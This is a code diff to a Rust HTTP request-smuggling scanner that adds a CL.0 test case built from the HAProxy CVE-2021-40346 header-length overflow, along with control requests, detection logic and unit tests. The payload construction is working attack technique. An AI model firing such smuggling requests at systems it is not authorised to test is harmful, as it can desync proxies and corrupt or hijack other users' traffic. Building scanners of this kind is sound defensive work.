@@ -51,7 +51,8 @@ const EXTRA_BASELINES: usize = 2;
 const SURPLUS_WAIT: Duration = Duration::from_secs(1);
 
 /// Cases in a row whose follow-up got no answer on the connection of the setup
-/// request after which the CL.0 check gives up.
+/// request after which the CL.0 check gives up, unless an earlier one did. Then
+/// the target keeps connections open and only turned these requests down.
 const NOT_REUSED_LIMIT: usize = 2;
 
 /// Body-size ratio below which two otherwise same-status responses are treated
@@ -112,6 +113,12 @@ enum LengthField {
     /// On a continuation line, thus a part of the header before it to a parser
     /// that supports line folding.
     Folded,
+    /// Spelled as usual, behind a header whose name is 256 bytes longer than
+    /// `Content-Length`. HAProxy before 2.0.25, 2.2.17, 2.3.14 and 2.4.4 stored
+    /// that length in one byte and added the carry to the length of the value. The
+    /// back-end then got `Content-Length: 0`, the zero being the next character of
+    /// the name, and the body behind it (CVE-2021-40346).
+    AfterLongName,
 }
 
 impl LengthField {
@@ -120,6 +127,18 @@ impl LengthField {
             Self::Plain => format!("Content-Length: {length}\r\n"),
             Self::SpaceBeforeColon => format!("Content-Length : {length}\r\n"),
             Self::Folded => format!("X-Smugglex-Fold: 1\r\n Content-Length: {length}\r\n"),
+            Self::AfterLongName => {
+                let name = format!("Content-Length{:0<256}", "");
+                format!("{name}:\r\nContent-Length: {length}\r\n")
+            }
+        }
+    }
+
+    /// Whether a server is right not to take this for a `Content-Length`.
+    fn is_misspelled(self) -> bool {
+        match self {
+            Self::Plain | Self::AfterLongName => false,
+            Self::SpaceBeforeColon | Self::Folded => true,
         }
     }
 }
@@ -134,6 +153,10 @@ struct Cl0Case {
     /// corrupt the follow-up on a vulnerable target just like the attack does; a
     /// blank line in front of a request is skipped (RFC 9112 section 2.2).
     control: String,
+    /// The same request without a body, the control for servers that answer such
+    /// a blank line with an error. Its length is spelled as usual: HAProxy forwards
+    /// the overflowing header twice if it is 0, and a back-end may refuse that.
+    bodiless: String,
 }
 
 /// A setup request and the follow-up sent right after its answer.
@@ -226,16 +249,17 @@ pub async fn run_cl0_check(params: ConnectionDesyncParams<'_>) -> Result<CheckRe
 
     let mut diagnostics = Vec::new();
     let mut not_reused = 0;
+    let mut reused = false;
     for (case_index, case) in cases.iter().enumerate() {
         match probe.test(case).await {
             Outcome::Clean(diagnostic) => {
-                not_reused = 0;
+                reused = true;
                 diagnostics.extend(diagnostic);
             }
             Outcome::NotReused(diagnostic) => {
                 diagnostics.push(diagnostic);
                 not_reused += 1;
-                if not_reused == NOT_REUSED_LIMIT {
+                if !reused && not_reused == NOT_REUSED_LIMIT {
                     break;
                 }
             }
@@ -301,7 +325,7 @@ impl<'a> Probe<'a> {
 
     async fn test(&self, case: &Cl0Case) -> Outcome {
         let note = |what: &str| format!("{what}:{}", case.name);
-        if case.length_field != LengthField::Plain {
+        if case.length_field.is_misspelled() {
             // A front-end that does not know an odd spelling reads the body as a
             // second request of ours. Both hops then agree and nothing is
             // smuggled, but the plain attack below could not tell.
@@ -353,16 +377,26 @@ impl<'a> Probe<'a> {
         let Some(parser) = parser else {
             return self.explained_by_target(not_reproduced).await;
         };
-        if case.length_field != LengthField::Plain && parser != Parser::BackEnd {
+        if case.length_field.is_misspelled() && parser != Parser::BackEnd {
             return Outcome::Clean(Some(note("cl0_length_field_ignored")));
         }
 
-        for step in CONFIRMATION_STEPS {
+        let mut control = &case.control;
+        for (position, step) in CONFIRMATION_STEPS.into_iter().enumerate() {
             let (request, expected, diagnostic) = match step {
-                Step::Control => (&case.control, &self.baseline, note("cl0_control_differs")),
+                Step::Control => (control, &self.baseline, note("cl0_control_differs")),
                 Step::Attack => (&case.attack, &shifted, not_reproduced.clone()),
             };
-            let as_expected = self.exchange(request).await.is_ok_and(|exchange| {
+            let mut exchange = self.exchange(request).await;
+            if position == 0
+                && exchange
+                    .as_ref()
+                    .is_ok_and(|control| self.rejects_blank_line(control, &first, &shifted))
+            {
+                control = &case.bodiless;
+                exchange = self.exchange(control).await;
+            }
+            let as_expected = exchange.is_ok_and(|exchange| {
                 // A back-end that ignores the body answers the setup request the
                 // same way whatever the body says. A filter that looks into it
                 // does not.
@@ -380,6 +414,23 @@ impl<'a> Probe<'a> {
             first,
             parser,
         }
+    }
+
+    /// Whether the follow-up of a control with a blank line failed because of that
+    /// line. Its answer must be another one than after the attack: then it depends
+    /// on what the body says, so the server read the body as a request. If any
+    /// body at all gets the same error, for example because the back-end hangs up
+    /// over it, a control without a body would prove nothing.
+    fn rejects_blank_line(
+        &self,
+        control: &Exchange,
+        attack: &Exchange,
+        shifted: &ResponseObservation,
+    ) -> bool {
+        same_status(&control.setup, &attack.setup)
+            && control.followup.as_ref().is_some_and(|answer| {
+                self.is_evidence(answer) && !responses_equivalent(answer, shifted)
+            })
     }
 
     async fn pause(&self) {
@@ -717,6 +768,11 @@ fn build_cases(params: &ConnectionDesyncParams<'_>, baseline_status: Option<u16>
             LengthField::SpaceBeforeColon,
         ),
         ("folded-line", params.method, LengthField::Folded),
+        (
+            "long-header-name",
+            params.method,
+            LengthField::AfterLongName,
+        ),
     ]
     .into_iter()
     .filter(|(name, _, _)| *name != "get" || params.method != "GET")
@@ -726,6 +782,7 @@ fn build_cases(params: &ConnectionDesyncParams<'_>, baseline_status: Option<u16>
         length_field,
         attack: build_setup_request(params, method, length_field, &head),
         control: build_setup_request(params, method, length_field, "\r\n"),
+        bodiless: build_setup_request(params, method, LengthField::Plain, ""),
     })
     .collect()
 }
@@ -865,9 +922,9 @@ mod tests {
         let mut p = params(&pb, &headers, &cookies);
         p.max_payloads = None;
         let cases = build_cases(&p, Some(200));
-        assert_eq!(cases.len(), 4);
+        assert_eq!(cases.len(), 5);
         for case in &cases {
-            for request in [&case.attack, &case.control] {
+            for request in [&case.attack, &case.control, &case.bodiless] {
                 let (head, body) = request.split_once("\r\n\r\n").unwrap();
                 let lines: Vec<&str> = head.lines().collect();
                 let count = |name: &str| {
@@ -888,7 +945,7 @@ mod tests {
                 assert_eq!(count("Transfer-Encoding"), 0);
                 let length = lines
                     .iter()
-                    .find(|line| line.contains("Content-Length"))
+                    .find(|line| line.contains("Content-Length") && !line.ends_with(':'))
                     .unwrap();
                 let length = length.rsplit(' ').next().unwrap();
                 assert_eq!(length.parse::<usize>().unwrap(), body.len());
@@ -899,6 +956,8 @@ mod tests {
             // An unfinished head: no blank line, and no end of its last line.
             assert!(case.attack.ends_with("\r\nX-Smugglex: "));
             assert!(case.control.ends_with("\r\n\r\n\r\n"));
+            assert!(case.bodiless.contains("\r\nContent-Length: 0\r\n"));
+            assert!(!case.bodiless.contains("Content-Length0"));
         }
         let followup = build_followup(&p, "close");
         assert_eq!(followup.matches("Connection: ").count(), 1);
@@ -916,11 +975,28 @@ mod tests {
         let names: Vec<&str> = build_cases(&p, Some(200)).iter().map(|c| c.name).collect();
         assert_eq!(
             names,
-            ["configured-method", "space-before-colon", "folded-line"]
+            [
+                "configured-method",
+                "space-before-colon",
+                "folded-line",
+                "long-header-name"
+            ]
         );
         // The inner request must not be answered like the route itself.
         assert!(build_cases(&p, Some(200))[0].attack.contains("PROPFIND /"));
         assert!(!build_cases(&p, Some(400))[0].attack.contains("PROPFIND /"));
+    }
+
+    /// The low byte of its length has to be the length of `Content-Length`.
+    #[test]
+    fn long_header_name_overflows_to_content_length() {
+        let lines = LengthField::AfterLongName.line(7);
+        let (long, real) = lines.split_once("\r\n").unwrap();
+        let name = long.strip_suffix(':').unwrap();
+        assert_eq!(name.len() % 256, "Content-Length".len());
+        assert_eq!(name.len() / 256, 1, "the length of the value, 0");
+        assert!(name.starts_with("Content-Length0"));
+        assert_eq!(real, "Content-Length: 7\r\n");
     }
 
     #[test]
